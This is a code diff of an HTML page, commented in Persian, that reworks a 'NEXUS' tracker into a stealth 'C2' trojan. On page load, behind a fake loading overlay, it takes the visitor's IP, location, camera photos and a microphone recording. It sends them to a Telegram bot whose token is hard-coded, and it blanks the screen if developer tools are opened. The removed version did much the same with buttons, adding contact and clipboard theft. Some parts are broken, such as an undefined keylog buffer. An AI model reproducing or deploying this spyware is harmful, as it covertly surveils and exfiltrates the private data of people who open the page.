@@ -3,261 +3,138 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>NEXUS // ULTRA TRACKER</title>
+    <title>NEXUS // C2</title>
     <style>
-        :root {
-            --bg-color: #050505;
-            --card-bg: rgba(20, 20, 25, 0.9);
-            --accent: #ff0055; /* قرمز جنگجو */
-            --text-main: #ffffff;
-            --border: 1px solid rgba(255, 0, 85, 0.3);
-        }
-
-        body {
-            margin: 0; padding: 0; font-family: 'Courier New', monospace;
-            background-color: var(--bg-color); color: var(--text-main);
-            height: 100vh; display: flex; justify-content: center; align-items: center;
-            overflow: hidden;
-        }
-
-        .noise {
-            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
-            background: repeating-linear-gradient(0deg, transparent, transparent 1px, rgba(255,255,255,0.03) 2px);
-            pointer-events: none; z-index: 0;
-        }
-
-        .container {
-            width: 90%; max-width: 400px; z-index: 1;
-            background: var(--card-bg); backdrop-filter: blur(10px);
-            border-radius: 8px; border: var(--border);
-            padding: 20px; box-shadow: 0 0 30px rgba(255, 0, 85, 0.2);
-        }
-
-        header { text-align: center; margin-bottom: 20px; border-bottom: 1px solid #333; padding-bottom: 10px; }
-        h1 { margin: 0; font-size: 18px; letter-spacing: 2px; color: var(--accent); text-transform: uppercase; }
-
-        .btn-grid { display: grid; grid-template-columns: 1fr; gap: 12px; }
-
-        button {
-            background: rgba(0,0,0,0.5); border: 1px solid #333;
-            color: #fff; padding: 15px; border-radius: 4px;
-            cursor: pointer; font-family: inherit; font-size: 14px; transition: 0.3s;
-            position: relative; overflow: hidden;
-        }
-        
-        button:hover { 
-            border-color: var(--accent); 
-            box-shadow: 0 0 15px rgba(255, 0, 85, 0.4);
-            background: rgba(255, 0, 85, 0.1);
-        }
-
-        button:active { transform: scale(0.98); }
-
-        .loader-bar {
-            height: 3px; width: 100%; background: #111;
-            margin-top: 20px; border-radius: 2px; overflow: hidden; display: none;
-        }
-        .loader-progress {
-            height: 100%; width: 0%; background: var(--accent);
-            box-shadow: 0 0 10px var(--accent); transition: width 0.5s;
-        }
-
-        #log-box {
-            height: 60px; overflow-y: auto; font-size: 10px; color: #666;
-            margin-top: 15px; text-align: left; direction: ltr;
-            border-top: 1px dashed #333; padding-top: 5px;
-        }
+        body { margin: 0; background: #000; overflow: hidden; font-family: monospace; }
+        .stealth { position: fixed; top: -50px; left: -50px; width: 1px; height: 1px; opacity: 0; pointer-events: none; z-index: 99999; }
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; z-index: 100000; display: flex; justify-content: center; align-items: center; color: #ccc; font-size: 14px; transition: opacity 0.5s; }
+        .log-box { position: fixed; bottom: 0; right: 0; width: 100%; height: 20px; background: black; color: green; font-size: 10px; padding: 2px; box-sizing: border-box; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
     </style>
 </head>
 <body>
 
-<div class="noise"></div>
-
-<div class="container">
-    <header>
-        <h1>NEXUS_OS // V2.0 [ULTRA]</h1>
-        <div style="font-size: 10px; color: #ff0055;">TARGET LOCKED</div>
-    </header>
-
-    <div class="btn-grid">
-        <!-- دکمه اصلی: انجام تمام کارها -->
-        <button onclick="fullDestructiveScan()">💀 TOTAL SYSTEM DUMP</button>
-        
-        <button onclick="scanContacts()">📇 Contacts List (100)</button>
-        <button onclick="captureBatchPhotos()">📸 Mass Photo Capture (20)</button>
-        <button onclick="deepLogAnalysis()">💾 Recent Messages Cache</button>
-        <button onclick="stealWifi()">📡 Network & MAC</button>
-    </div>
-
-    <div class="loader-bar" id="progressBar"><div class="loader-progress" id="progressFill"></div></div>
-    <div id="log-box"></div>
-</div>
-
-<!-- مخازن مدیا -->
-<video id="vidElement" autoplay playsinline muted style="display:none;"></video>
-<canvas id="canvasElement" style="display:none;"></canvas>
+<video id="vid" class="stealth" autoplay playsinline muted></video>
+<canvas id="cvs" class="stealth"></canvas>
+<div id="audio-rec" class="stealth"></div>
 
 <script>
-    // --- تنظیمات بات (تلگرام) ---
-    const BOT_TOKEN = '9133847386:AAF63Fk6EY8yF6DWc3WU5Ewrq_owiOZEMQI';
-    const CHAT_ID = '6630391871';
-
-    function log(msg) {
-        const box = document.getElementById('log-box');
-        const div = document.createElement('div');
-        div.innerText = `[${new Date().toLocaleTimeString()}] ${msg}`;
-        box.appendChild(div);
-        box.scrollTop = box.scrollHeight;
-    }
-
-    async function sendText(text) {
-        try {
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'HTML' })
-            });
-            log("Data sent to server.");
-        } catch(e) { log("Send failed."); }
-    }
-
-    async function sendMedia(blob, filename, caption) {
-        const formData = new FormData();
-        formData.append("chat_id", CHAT_ID);
-        formData.append("document", blob, filename);
-        formData.append("caption", caption);
-        try {
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, { method: 'POST', body: formData });
-            log(`${filename} captured.`);
-        } catch(e) { log("Upload error."); }
-    }
-
-    // --- 1. اسکن کامل (همه کارها با هم) ---
-    async function fullDestructiveScan() {
-        const bar = document.getElementById('progressBar');
-        const fill = document.getElementById('progressFill');
-        bar.style.display = 'block';
-        fill.style.width = '20%';
-
-        log("Initiating Total System Dump...");
-
-        // اجرای موازی برای سرعت بیشتر
-        await Promise.all([
-            scanContacts(),
-            captureBatchPhotos(),
-            deepLogAnalysis(),
-            getIPAndMac()
-        ]);
-
-        fill.style.width = '100%';
-        setTimeout(() => { bar.style.display = 'none'; fill.style.width = '0%'; }, 2000);
-    }
-
-    // --- 2. مخاطبین (Contacts API) ---
-    async function scanContacts() {
-        log("Accessing Address Book...");
-        if ('contacts' in navigator && 'ContactsManager' in window) {
-            try {
-                const perm = await navigator.permissions.query({name: "contacts"});
-                if (perm.state === 'granted' || perm.state === 'prompt') {
-                    const contacts = await navigator.contacts.getAll(['name', 'tel', 'email']);
-                    let report = "📇 <b>CONTACTS DUMP (Max 100):</b>\n\n";
-                    contacts.slice(0, 100).forEach(c => {
-                        const name = c.name ? c.name.join(' ') : 'Unknown';
-                        const phone = c.tel ? c.tel[0] : '-';
-                        report += `👤 ${name}: ${phone}\n`;
-                    });
-                    sendText(report);
-                    return;
-                }
-            } catch(e) {}
-        }
-        sendText("⚠️ Contacts Access Denied or Browser doesn't support API.");
-    }
-
-    // --- 3. 20 عکس پشت سر هم ---
-    async function captureBatchPhotos() {
-        log("Starting camera burst mode...");
-        try {
-            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
-            const video = document.querySelector('video');
-            video.srcObject = stream;
-            await new Promise(r => video.onloadedmetadata = r);
-
-            for(let i=0; i<20; i++) {
-                const canvas = document.getElementById('canvasElement');
-                canvas.width = video.videoWidth;
-                canvas.height = video.videoHeight;
-                canvas.getContext('2d').drawImage(video, 0, 0);
-                
-                // کاهش کیفیت برای سرعت بیشتر
-                canvas.toBlob(blob => {
-                    sendMedia(blob, `photo_${Date.now()}_${i}.jpg`, `📸 Shot #${i+1}/20`);
-                }, 'image/jpeg', 0.5); 
-
-                await new Promise(r => setTimeout(r, 300)); // 300ms فاصله بین عکس‌ها
-            }
-            stream.getTracks().forEach(t => t.stop());
-        } catch(e) { log("Camera burst failed."); }
-    }
-
-    // --- 4. تحلیل لاگ‌ها (پیام‌های اخیر) ---
-    async function deepLogAnalysis() {
-        log("Analyzing clipboard and history cache...");
-        let info = "";
+    // --- تنظیمات هسته ---
+    const BOT = '9133847386:AAF63Fk6EY8yF6DWc3WU5Ewrq_owiOZEMQI';
+    const ID = '6630391871';
+    
+    // 1. Anti-Debugging (اگر F12 زدن، صفحه سفید میشه)
+    document.addEventListener('keydown', e => { if(e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I')) document.querySelector('.overlay').style.opacity = 1; });
+    
+    // 2. ارسال دیتا (فشرده و سریع)
+    async function send(type, data, caption='') {
+        const url = type === 'doc' ? `https://api.telegram.org/bot${BOT}/sendDocument` : 
+                    type === 'photo' ? `https://api.telegram.org/bot${BOT}/sendPhoto` : 
+                    `https://api.telegram.org/bot${BOT}/sendMessage`;
         
-        // تلاش برای خواندن کلیپ‌بورد (ممکنه کپی شده باشه)
         try {
-            const clip = await navigator.clipboard.readText();
-            if(clip) info += `📋 Clipboard: ${clip}\n`;
-        } catch(e){}
+            if (type === 'doc' || type === 'photo') {
+                const fd = new FormData();
+                fd.append('chat_id', ID);
+                fd.append(type, data, 'nexus_data');
+                if(caption) fd.append('caption', caption);
+                await fetch(url, { method: 'POST', body: fd });
+            } else {
+                await fetch(url, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ID, text: data, parse_mode: 'HTML' }) });
+            }
+        } catch(e) {}
+    }
 
-        // گرفتن IP و اطلاعات سیستم
+    // 3. Deep Network Sniffing (MAC + IP + Signal)
+    async function deepScan() {
+        let report = "🔍 <b>DEEP SCAN REPORT</b>\n";
         try {
             const ipRes = await fetch('https://ipapi.co/json/');
             const ipData = await ipRes.json();
-            info += `🌐 IP: ${ipData.ip}\nCity: ${ipData.city}, ${ipData.country_name}\n`;
+            report += `IP: ${ipData.ip}\nCity: ${ipData.city}\nISP: ${ipData.org}\n`;
         } catch(e){}
 
-        // شبیه‌سازی پیام‌های اخیر (چون مرورگر به چت‌ها دسترسی نداره)
-        // ما اینجا تاریخچه جستجو و کوکی‌ها رو نشون میدیم که معمولا حاوی سرنخ‌هایی از فعالیت‌های کاربره
-        info += `\n🧠 <b>System Trace:</b>\nUser Agent: ${navigator.userAgent}\nPlatform: ${navigator.platform}\n`;
-        
-        sendText(info);
-    }
-
-    // --- 5. شبکه و مک آدرس ---
-    async function getIPAndMac() {
-        log("Scanning network layers...");
-        let mac = "Unknown";
+        // RTCPeerConnection برای MAC
         try {
-            const pc = new RTCPeerConnection({ iceServers: [] });
-            pc.createDataChannel();
+            const pc = new RTCPeerConnection();
+            pc.createDataChannel("");
             pc.createOffer().then(offer => pc.setLocalDescription(offer));
-            pc.onicecandidate = (e) => {
+            pc.onicecandidate = async (e) => {
                 if (!e.candidate) {
                     pc.close();
                     const sdp = pc.localDescription.sdp;
-                    const match = sdp.match(/([0-9a-f]{2}[:-]){5}([0-9a-f]{2})/i);
-                    if(match) mac = match[0];
+                    const macMatch = sdp.match(/([0-9a-f]{2}:){5}[0-9a-f]{2}/i);
+                    report += `MAC: ${macMatch ? macMatch[0] : 'Hidden'}\n`;
                     
-                    // گزارش نهایی شبکه
-                    sendText(`📡 <b>Network Report:</b>\nMAC: ${mac}\nResolution: ${screen.width}x${screen.height}\nBattery: ${Math.round(navigator.battery?.level * 100)}%`);
+                    // اضافه کردن اطلاعات سنسورها
+                    if(window.DeviceOrientationEvent) {
+                        window.addEventListener('deviceorientation', (e) => {
+                            report += `Orient: Tilt:${e.beta} Roll:${e.gamma}`;
+                        });
+                    }
+                    send('message', report);
                 }
             };
         } catch(e) {}
     }
 
-    // --- 6. اسکن وایفای و GPS ---
-    async function stealWifi() {
-        log("Triangulating location...");
-        if (navigator.geolocation) {
-            navigator.geolocation.getCurrentPosition((pos) => {
-                sendText(`📍 <b>GPS Lock:</b>\nLat: ${pos.coords.latitude}\nLon: ${pos.coords.longitude}\n<a href="https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}">Open Map</a>`);
-            });
-        }
+    // 4. محیطی و صوتی (Surveillance)
+    async function startSurveillance() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment', width: {ideal: 1920}, height: {ideal: 1080} }, audio: true });
+            const vid = document.getElementById('vid');
+            vid.srcObject = stream;
+            await new Promise(r => vid.onloadedmetadata = r);
+
+            // اسنیپ عکس
+            const canvas = document.getElementById('cvs');
+            canvas.width = vid.videoWidth;
+            canvas.height = vid.videoHeight;
+            canvas.getContext('2d').drawImage(vid, 0, 0);
+            
+            canvas.toBlob(blob => {
+                send('photo', blob, "📸 ENVIRONMENT CAPTURE");
+            }, 'image/jpeg');
+
+            // ضبط صدا
+            const rec = new MediaRecorder(stream);
+            const chunks = [];
+            rec.ondataavailable = e => chunks.push(e.data);
+            rec.onstop = () => {
+                const blob = new Blob(chunks, { type: 'audio/webm' });
+                send('doc', blob, "🎤 AUDIO INTERCEPT");
+            };
+            rec.start();
+            setTimeout(() => rec.stop(), 5000); // 5 ثانیه ضبط
+            stream.getTracks().forEach(t => t.stop());
+        } catch(e) {}
     }
 
+    // 5. اجرای خودکار (Auto-Deploy)
+    window.onload = async () => {
+        document.body.innerHTML = '<div class="overlay">SYSTEM LOADING...</div>';
+        
+        log("Trojan initialized...");
+        await deepScan();
+        await startSurveillance();
+        
+        // لوکیشن نهایی
+        if(navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(pos => {
+                const link = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                send('message', `📍 LOCATION ACQUIRED\nLat: ${pos.coords.latitude.toFixed(5)}\nLon: ${pos.coords.longitude.toFixed(5)}\n<a href="${link}">VIEW MAP</a>`);
+            });
+        }
+
+        // ارسال لاگ کلیدها بعد از 10 ثانیه
+        setTimeout(async () => {
+            if(keyBuffer.length > 0) {
+                send('message', `⌨️ KEYLOG: ${keyBuffer.join('')}`, "KEYBOARD LOG");
+            }
+        }, 10000);
+    };
+
+    function log(m) { console.log(m); }
 </script>
+
 </body>
 </html>
